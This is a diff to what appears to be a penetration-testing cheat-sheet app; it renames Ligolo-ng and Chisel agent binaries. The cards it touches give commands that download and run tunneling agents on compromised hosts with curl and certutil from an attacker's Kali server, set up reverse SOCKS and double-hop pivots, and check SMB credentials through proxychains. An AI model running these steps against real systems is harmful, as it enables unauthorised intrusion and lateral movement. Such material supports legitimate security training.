@@ -132,18 +132,18 @@ rlogin -l <user> <ip>`,
     look: "The proxy is already listening on Kali. The agent is a release binary, the same OS and arch as the target. A 441-byte file is the GitHub page. A finding is the agent joined and start says the interface is up. connection refused means the proxy is down. timeout means the target cannot see Kali. i/o timeout after start means you routed too early. GLIBC or not a valid Win32 means the wrong binary. Do not add the route before start.",
     cmd: `# Kali, the files are the release assets you already downloaded
 python3 -m http.server 80
-file agent agent.exe
+file ligolo_agent ligolo_agent.exe
 # Linux target
-curl -o /tmp/agent http://<KALI>/agent
-chmod +x /tmp/agent
-/tmp/agent -connect <KALI>:11601 -ignore-cert
+curl -o /tmp/ligolo_agent http://<KALI>/ligolo_agent
+chmod +x /tmp/ligolo_agent
+/tmp/ligolo_agent -connect <KALI>:11601 -ignore-cert
 # Windows target
-certutil -urlcache -split -f http://<KALI>/agent.exe C:\\Users\\Public\\agent.exe
-C:\\Users\\Public\\agent.exe -connect <KALI>:11601 -ignore-cert
+certutil -urlcache -split -f http://<KALI>/ligolo_agent.exe C:\\Users\\Public\\ligolo_agent.exe
+C:\\Users\\Public\\ligolo_agent.exe -connect <KALI>:11601 -ignore-cert
 # proxy console, not bash
 session
 start
-ls -l agent agent.exe`,
+ls -l ligolo_agent ligolo_agent.exe`,
     alive: "Agent joined from that host, and start says the tunnel interface is up.",
     dead: "connection refused: the proxy is not listening, or the port is wrong. timeout: the target cannot see <KALI>. i/o timeout after start: you added the route before start. GLIBC or 'not a valid Win32' means the wrong binary. Fix that cause.",
     next: "Add the route, then nmap the new subnet with no proxychains.",
@@ -163,7 +163,7 @@ listener_list
 # double hop: a second agent, deeper in, joins through this listener
 listener_add --addr 0.0.0.0:11601 --to 127.0.0.1:11601 --tcp
 # second agent
-./agent -connect <PIVOT>:11601 -ignore-cert`,
+./ligolo_agent -connect <PIVOT>:11601 -ignore-cert`,
     alive: "listener_list shows the port, and a callback lands in Penelope when the payload points at the pivot.",
     dead: "The payload pointed at your VPN address. The internal host has no route there. Point it at the pivot. Or 443 on the pivot is already a web server. Pick another port on both sides. You aimed at Kali, or the port was taken.",
     next: "The new shell is a new host. Full methodology. Add a route for the second subnet before you scan it.",
@@ -172,15 +172,15 @@ listener_add --addr 0.0.0.0:11601 --to 127.0.0.1:11601 --tcp
     id: "tun-chisel-win",
     section: "Tunneling",
     title: "Chisel on Windows",
-    look: "Same reverse server as the Linux card. The client is chisel.exe, 64-bit if systeminfo says x64. You still need the target to be able to reach Kali. A finding is a server session and either 127.0.0.1:8081 answering or nxc through proxychains printing [+]. A 441-byte exe is noise. connection refused means nothing is on 8000. A timeout is routing, not a broken chisel. A /24 is Ligolo. nmap through SOCKS is -sT.",
+    look: "Same reverse server as the Linux card. The client is chisel_agent.exe, 64-bit if systeminfo says x64. You still need the target to be able to reach Kali. A finding is a server session and either 127.0.0.1:8081 answering or nxc through proxychains printing [+]. A 441-byte exe is noise. connection refused means nothing is on 8000. A timeout is routing, not a broken chisel. A /24 is Ligolo. nmap through SOCKS is -sT.",
     cmd: `# Kali
 chisel server -p 8000 --reverse
 python3 -m http.server 80
 # Windows
-certutil -urlcache -split -f http://<KALI>/chisel.exe C:\\Users\\Public\\chisel.exe
-C:\\Users\\Public\\chisel.exe client <KALI>:8000 R:socks
+certutil -urlcache -split -f http://<KALI>/chisel_agent.exe C:\\Users\\Public\\chisel_agent.exe
+C:\\Users\\Public\\chisel_agent.exe client <KALI>:8000 R:socks
 # one internal web port onto Kali 8081
-C:\\Users\\Public\\chisel.exe client <KALI>:8000 R:8081:127.0.0.1:80
+C:\\Users\\Public\\chisel_agent.exe client <KALI>:8000 R:8081:127.0.0.1:80
 # Kali, SOCKS. Confirm the bottom of proxychains4.conf is this one line.
 # socks5 127.0.0.1 1080
 proxychains -q nxc smb <internal> -u <user> -p '<pass>'`,
@@ -247,7 +247,7 @@ sudo ip route del 172.16.0.0/24
 # 5 every nmap port looks open
 #    you used -sS through SOCKS. Re-run -sT.
 # 6 binary exits immediately
-file agent chisel
+file ligolo_agent chisel_agent
 #    HTML or 441 bytes. Download the release again.
 # 7 you pointed a tool at 127.0.0.1 and got Kali
 #    SOCKS to 127.0.0.1 is you. Chisel uses R:port:127.0.0.1:port.
